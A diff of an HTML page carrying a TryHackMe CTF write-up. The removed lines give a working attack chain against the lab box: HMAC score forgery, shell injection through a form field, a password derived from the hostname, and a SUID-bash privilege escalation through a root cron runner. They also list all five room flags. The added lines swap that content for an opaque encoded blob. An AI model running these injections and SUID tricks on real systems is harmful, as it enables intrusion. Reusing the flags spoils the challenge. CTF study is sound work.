@@ -280,441 +280,394 @@ footer{border-top:1px solid var(--line)}
   <a class="mmenu-cta" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">Launch TryHackMe Room</a>
 </div>
 
-<main id="main">
-  <!-- 01 HERO -->
-  <section id="top">
-    <span class="section-rule" aria-hidden="true"></span>
-    <div class="frame">
-      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
-      <div class="eyebrow">
-        <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>The Unwinnable Game</p>
-          <p class="hud faint rhs">TryHackMe Sidequests 2026 · SQ1 Writeup</p>
-        </div>
-      </div>
-
-      <div class="hero-center">
-        <div class="app-badge" data-reveal>
-          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930" alt="TryHackMe Sidequests 2026 SQ1 Room Logo" loading="eager" decoding="async" referrerpolicy="no-referrer">
-          <div class="app-name-row">
-            <span class="num-pill">SQ1</span>
-            <span class="app-wordmark">Unwinnable<span>Game</span></span>
-            <span class="diff-badge diff-hard"><span class="diff-bars" aria-hidden="true"><i></i><i></i><i></i></span>Hard</span>
-          </div>
-        </div>
-
-        <h1 data-reveal>Nobody beats the <span class="app-hl">Yeti's</span> game.</h1>
-        <p class="hero-sub" data-reveal>
-          The Unwinnable Game is the start of Sidequests 2026 — a Bandit Yeti whack-a-mole game that can't be won honestly. Forge the client-side signature, break into the relay through command injection, and ride a deterministic password straight to root.
-        </p>
-
-        <div class="hero-actions" data-reveal>
-          <div class="btnrow">
-            <a class="btn btn-primary" href="#walkthrough">
-              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 17V3"/><path d="m6 11 6 6 6-6"/><path d="M19 21H5"/></svg>
-              Read Walkthrough
-            </a>
-            <button class="btn btn-outline copy-flag" type="button" data-flag-index="0">
-              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
-              <span>Copy First Flag</span>
-            </button>
-            <a class="btn btn-outline" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">
-              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M7 7h10v10"/><path d="M7 17 17 7"/></svg>
-              TryHackMe Room
-            </a>
-          </div>
-          <p class="hud faint">HMAC Forgery &middot; Command Injection &middot; Deterministic Creds &middot; Insecure Task Runner &middot; Root</p>
-          <div class="share">
-            <span class="hud share-label">Share</span>
-            <button class="btn btn-share" id="copyRoomBtn" type="button">
-              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
-              <span id="copyRoomLabel" aria-live="polite">Copy room link</span>
-            </button>
-            <a class="btn btn-share" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">THM</a>
-          </div>
-        </div>
-      </div>
-
-      <figure class="showcase">
-        <div class="showcase-bar">
-          <figcaption class="hud faint">Cypher Stream Relay &middot; Attack Summary</figcaption>
-          <p class="hud faint">relay &rarr; operator &rarr; root</p>
-        </div>
-        <div class="showcase-stage">
-          <span aria-hidden="true" class="tick tick-in-tl"></span>
-          <span aria-hidden="true" class="tick tick-in-tr"></span>
-          <span aria-hidden="true" class="tick tick-in-bl"></span>
-          <span aria-hidden="true" class="tick tick-in-br"></span>
-          <div class="pipeline-box">
-            <p class="hud app-hl">Five-Stage Compromise &middot; relay (uid 1001) &rarr; operator (uid 1002) &rarr; root</p>
-            <div class="pipeline-grid">
-              <div class="pcell">
-                <p class="hud faint">01 · Secret</p>
-                <p class="v">game.js</p>
-                <p>HMAC key shipped to the client, lets any score be signed.</p>
-              </div>
-              <div class="pcell">
-                <p class="hud faint">02 · RCE</p>
-                <p class="v">/api/recover</p>
-                <p>Household field dropped straight into a shell command.</p>
-              </div>
-              <div class="pcell">
-                <p class="hud faint">03 · Creds</p>
-                <p class="v">keygen.py</p>
-                <p>Operator password = sha256(hostname + fixed salt)[:16].</p>
-              </div>
-              <div class="pcell">
-                <p class="hud faint">04 · Runner</p>
-                <p class="v">cron (root)</p>
-                <p>Executes any file operator drops in its maintenance queue.</p>
-              </div>
-              <div class="pcell">
-                <p class="hud faint">05 · Root</p>
-                <p class="v">SUID bash</p>
-                <p>Dropped script sets the SUID bit &rarr; <code>bash -p</code>.</p>
-              </div>
-            </div>
-          </div>
-        </div>
-      </figure>
-    </div>
-  </section>
-
-  <!-- 02 HIGHLIGHTS -->
-  <section id="highlights">
-    <span class="section-rule" aria-hidden="true"></span>
-    <div class="frame">
-      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
-      <div class="eyebrow">
-        <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Concepts</p>
-          <p class="hud faint rhs">Web App &amp; Linux Privesc Fundamentals</p>
-        </div>
-      </div>
-
-      <div class="sec-head">
-        <h2 data-reveal>What's <span class="app-hl">inside</span>.</h2>
-      </div>
-
-      <ol class="grid-3">
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">01</p></div>
-          <h3>Client-Side Trust</h3>
-          <p>Any secret shipped in JavaScript — <code>SCORE_SECRET</code> included — is public the moment it reaches the browser.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">02</p></div>
-          <h3>HMAC Signatures</h3>
-          <p>A valid signature only proves possession of the key, not that the score was earned honestly — if the key leaks, so does the win.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">03</p></div>
-          <h3>OS Command Injection</h3>
-          <p>User input concatenated into a shell string lets <code>;</code>, <code>|</code>, and <code>$()</code> chain arbitrary commands onto the intended one.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">04</p></div>
-          <h3>Deterministic Secrets</h3>
-          <p>Deriving a password from <code>hash(hostname + fixed_salt)</code> means it never changes across re-deployments — "no state to lose" also means no entropy to protect.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">05</p></div>
-          <h3>Insecure Task Runners</h3>
-          <p>A root-owned process that blindly executes anything an unprivileged account drops into a watched folder is a privilege-escalation primitive in disguise.</p>
-        </li>
-        <li class="gcard" data-reveal>
-          <div class="gcard-top"><span></span><p class="hud faint">06</p></div>
-          <h3>SUID Abuse</h3>
-          <p>Setting the SUID bit on <code>/bin/bash</code> from a root context, then running <code>bash -p</code>, keeps the effective UID at root in the shell.</p>
-        </li>
-      </ol>
-    </div>
-  </section>
-
-  <!-- 03 WALKTHROUGH -->
-  <section id="walkthrough">
-    <span class="section-rule" aria-hidden="true"></span>
-    <div class="frame">
-      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
-      <div class="eyebrow">
-        <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">03</span><span class="faint" aria-hidden="true"> / </span>Walkthrough</p>
-          <p class="hud faint rhs">AttackBox &middot; Cypher Stream Relay</p>
-        </div>
-      </div>
-
-      <div class="sec-head">
-        <h2 data-reveal>Step-by-step <span class="app-hl">breach</span>.</h2>
-      </div>
-
-      <div class="walk-grid">
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 01</span><span class="hud faint">Recon</span></div>
-          <h3>Pull the Game's Source</h3>
-          <p>
-            <span class="inline-code">curl</span> the relay's <span class="inline-code">/static/game.js</span>. It hardcodes <strong>SCORE_SECRET</strong> and posts <span class="inline-code">{score, sig}</span> to <span class="inline-code">/api/score</span> — the comment in <span class="inline-code">app.py</span> even says the leak is the point.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 02</span><span class="hud faint">Forge the win</span></div>
-          <h3>Sign a Winning Score</h3>
-          <p>
-            Compute <span class="inline-code">HMAC-SHA256(SCORE_SECRET, "100")</span> locally, then POST it straight to <span class="inline-code">/api/score</span> with <span class="inline-code">curl -c cookies.txt</span> so the winning session is saved for every request after.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 03</span><span class="hud faint">First flag</span></div>
-          <h3>Open the Vault</h3>
-          <p>
-            Replay the saved cookie against <span class="inline-code">/vault</span>. The page drops the first flag and exposes a <strong>file recovery</strong> form that POSTs a <span class="inline-code">household</span> value to <span class="inline-code">/api/recover</span>.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 04</span><span class="hud faint">RCE</span></div>
-          <h3>Inject Into the Recovery Script</h3>
-          <p>
-            <span class="inline-code">app.py</span> builds <span class="inline-code">"/opt/cypher-stream/recover.sh " + household</span> and runs it with <span class="inline-code">shell=True</span>. Appending <span class="inline-code">; id</span> or <span class="inline-code">| id</span> to <span class="inline-code">household</span> executes as <strong>relay</strong> (uid 1001).
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 05</span><span class="hud faint">Loot &amp; notes</span></div>
-          <h3>Grab Flags &amp; Read History</h3>
-          <p>
-            Use the injection to <span class="inline-code">cat</span> <strong>user.txt</strong> and <strong>flag_enum.txt</strong>, then <span class="inline-code">.bash_history</span> — it shows a previous session running <span class="inline-code">keygen.py</span> and <span class="inline-code">su operator</span>.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 06</span><span class="hud faint">Deterministic creds</span></div>
-          <h3>Derive the Operator Password</h3>
-          <p>
-            <span class="inline-code">keygen.py</span> builds the password as <span class="inline-code">sha256(hostname + "ransommit-cypher-2026")[:16]</span>. Grab the hostname over the injection, then compute the same digest locally.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 07</span><span class="hud faint">Pivot</span></div>
-          <h3>Become Operator, Drop a Payload</h3>
-          <p>
-            Pipe the derived password into <span class="inline-code">su operator -c '...'</span> through the injection to copy a one-line script (<span class="inline-code">chmod u+s /bin/bash</span>) into <span class="inline-code">/home/operator/maintenance/</span>.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 08</span><span class="hud faint">Root</span></div>
-          <h3>Let Root Run It For You</h3>
-          <p>
-            <span class="inline-code">relay-maintenance-runner.py</span> runs as root and executes anything owned by operator in that folder. Seconds later <span class="inline-code">/bin/bash</span> is SUID — <span class="inline-code">bash -p</span> reads <strong>root.txt</strong> and <strong>operator.txt</strong>.
-          </p>
-        </article>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Forge &amp; Submit a Winning Score</span>
-          <button class="copy-btn" type="button" data-copy-target="forge-code">Copy</button>
-        </div>
-        <pre id="forge-code"><span class="cmt"># sign a round-number score with the leaked client-side secret</span>
-<span class="prompt">$</span> SIG=$(python3 -c "
-import hmac, hashlib
-secret = 'yeti-loves-round-numbers'
-score = '100'
-print(hmac.new(secret.encode(), score.encode(), hashlib.sha256).hexdigest())
-")
-
-<span class="cmt"># submit it and save the winning session cookie</span>
-<span class="prompt">$</span> curl -s -c cookies.txt -X POST http://TARGET:31337/api/score \
-    -H "Content-Type: application/json" \
-    -d "{\"score\": 100, \"sig\": \"$SIG\"}"
-{"message":"That's... not supposed to happen.","ok":true,"won":true}</pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Command Injection &rarr; Loot &amp; Hostname</span>
-          <button class="copy-btn" type="button" data-copy-target="inj-code">Copy</button>
-        </div>
-        <pre id="inj-code"><span class="cmt"># confirmed RCE as uid 1001 (relay)</span>
-<span class="prompt">$</span> curl -s -b cookies.txt -X POST http://TARGET:31337/api/recover \
-    -H "Content-Type: application/x-www-form-urlencoded" \
-    --data-urlencode "household=test; id"
-uid=1001(relay) gid=1001(relay) groups=1001(relay)
-
-<span class="cmt"># pull the loot that feeds the next stage</span>
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; cat /home/relay/user.txt"
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; cat /opt/cypher-stream/flag_enum.txt"
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; cat /opt/cypher-stream/keygen.py"
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; hostname"
-tryhackme-2404</pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Deterministic Password &rarr; Operator &rarr; SUID Root</span>
-          <button class="copy-btn" type="button" data-copy-target="priv-code">Copy</button>
-        </div>
-        <pre id="priv-code"><span class="cmt"># keygen.py: password = sha256(hostname + ROTATION_SALT)[:16]</span>
-<span class="prompt">$</span> python3 -c "
-import hashlib
-hostname = 'tryhackme-2404'
-salt = 'ransommit-cypher-2026'
-print(hashlib.sha256((hostname + salt).encode()).hexdigest()[:16])
-"
-88986b5ea2e6d9c5
-
-<span class="cmt"># base64 a tiny payload to sidestep quoting through curl -> shell -> su</span>
-<span class="prompt">$</span> PAYLOAD=$(echo -e '#!/bin/bash\nchmod u+s /bin/bash' | base64 -w0)
-
-<span class="cmt"># write it into operator's watched maintenance folder via su</span>
-<span class="prompt">$</span> curl -s -b cookies.txt -X POST http://TARGET:31337/api/recover \
-    -H "Content-Type: application/x-www-form-urlencoded" \
-    --data-urlencode "household=test; mkdir -p /tmp/x; echo $PAYLOAD | base64 -d > /tmp/x/pwn.sh; \
-      echo 88986b5ea2e6d9c5 | su operator -c 'cp /tmp/x/pwn.sh /home/operator/maintenance/pwn.sh && \
-      chmod +x /home/operator/maintenance/pwn.sh'"
-
-<span class="cmt"># root's maintenance runner picks it up within seconds</span>
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; ls -la /bin/bash"
--rwsr-xr-x 1 root root 1446024 /bin/bash
-
-<span class="cmt"># and root is yours</span>
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; /bin/bash -p -c 'cat /root/root.txt'"
-THM{the_yeti_trusted_too_soon}</pre>
-      </div>
-
-      <div id="chain" class="table-wrap">
-        <table>
-          <thead>
-            <tr>
-              <th>Stage</th>
-              <th>Weakness</th>
-              <th>Artifact</th>
-              <th>Result</th>
-            </tr>
-          </thead>
-          <tbody>
-            <tr>
-              <td><strong>1 &middot; Forge</strong></td>
-              <td>Secret shipped to client</td>
-              <td><code>static/game.js</code> &middot; <code>SCORE_SECRET</code></td>
-              <td><span class="tag-cell warn">Any score signable</span></td>
-            </tr>
-            <tr>
-              <td><strong>2 &middot; Foothold</strong></td>
-              <td>OS command injection</td>
-              <td><code>/api/recover</code> &middot; <code>household</code> param</td>
-              <td><span class="tag-cell ok">RCE as relay</span></td>
-            </tr>
-            <tr>
-              <td><strong>3 &middot; Notes</strong></td>
-              <td>Secrets left in enum output</td>
-              <td><code>flag_enum.txt</code></td>
-              <td><span class="tag-cell ok">Flag recovered</span></td>
-            </tr>
-            <tr>
-              <td><strong>4 &middot; Creds</strong></td>
-              <td>Deterministic password derivation</td>
-              <td><code>keygen.py</code> &middot; hostname + fixed salt</td>
-              <td><span class="tag-cell warn">Operator password known</span></td>
-            </tr>
-            <tr>
-              <td><strong>5 &middot; Root</strong></td>
-              <td>Root runner trusts operator-owned files</td>
-              <td><code>relay-maintenance-runner.py</code></td>
-              <td><span class="tag-cell ok">SUID bash &rarr; root</span></td>
-            </tr>
-          </tbody>
-        </table>
-      </div>
-    </div>
-  </section>
-
-  <!-- 04 ANSWERS & FLAGS -->
-  <section id="answers">
-    <span class="section-rule" aria-hidden="true"></span>
-    <div class="frame">
-      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
-      <div class="eyebrow">
-        <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">04</span><span class="faint" aria-hidden="true"> / </span>Flags</p>
-          <p class="hud faint rhs">Verified · All 5 Flags Captured</p>
-        </div>
-      </div>
-
-      <div class="split-cta">
-        <div class="split-panel">
-          <p class="hud app-hl">Room Complete &middot; relay &rarr; operator &rarr; root</p>
-          <h3>The game was never winnable — <span class="app-hl">the box was.</span></h3>
-          <p>
-            Five chained flaws take you from a game you can't honestly win to a root shell: a client-exposed signing key, a textbook shell injection, secrets left behind in a previous session's trail, a password that never changes between re-images, and a "privileged helper" that trusts anything an unprivileged account hands it.
-          </p>
-          <ul class="check-row hud">
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>HMAC Forged</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>RCE as relay</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Operator Pivot</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Root via SUID</li>
-          </ul>
-        </div>
-        <div class="flag-box">
-          <p class="hud">Final Flag &middot; Root</p>
-          <code class="flag-val">THM{the_yeti_trusted_too_soon}</code>
-          <button class="btn copy-flag" type="button" data-flag-index="4">
-            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
-            <span>Copy Flag</span>
-          </button>
-        </div>
-      </div>
-
-      <div class="answers-grid">
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 1</p>
-            <p class="acard-q">Claim the prize the game always promised.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{never_trust_a_client_side_scoreboard}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{never_trust_a_client_side_scoreboard}">Copy</button>
-          </div>
-        </div>
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 2</p>
-            <p class="acard-q">Your first foothold on the machine.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{the_stream_gives_up_its_files}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{the_stream_gives_up_its_files}">Copy</button>
-          </div>
-        </div>
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 3</p>
-            <p class="acard-q">The relay left notes to itself.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{the_key_was_hiding_in_the_comments}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{the_key_was_hiding_in_the_comments}">Copy</button>
-          </div>
-        </div>
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 4</p>
-            <p class="acard-q">The same recipe, every time.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{same_recipe_every_time}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{same_recipe_every_time}">Copy</button>
-          </div>
-        </div>
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 5</p>
-            <p class="acard-q">Who really runs the relay.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{the_yeti_trusted_too_soon}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{the_yeti_trusted_too_soon}">Copy</button>
-          </div>
-        </div>
-      </div>
-    </div>
-  </section>
+<main id="main" data-sq-title="Nobody beats the Yeti's game.">
+  <script type="application/octet-stream" id="sq-payload">
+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
